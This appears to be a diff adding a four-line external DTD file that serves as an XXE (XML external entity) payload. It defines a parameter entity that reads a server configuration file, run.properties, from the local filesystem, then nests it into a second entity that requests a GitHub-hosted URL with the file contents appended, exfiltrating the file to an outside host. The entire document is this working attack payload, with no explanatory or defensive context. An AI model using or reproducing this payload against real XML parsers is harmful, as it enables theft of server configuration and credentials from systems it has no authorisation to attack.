@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/conf/run.properties">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/EXFIL/%file;'>">
+%eval;
+%exfil;
